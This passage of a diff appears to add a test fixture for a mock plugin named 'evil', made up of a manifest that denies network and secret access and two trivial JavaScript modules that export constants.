+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "export const run = () => 1;\n",
+   "lib.mjs": "export const x = 2;\n"
+  }
+ }
+]
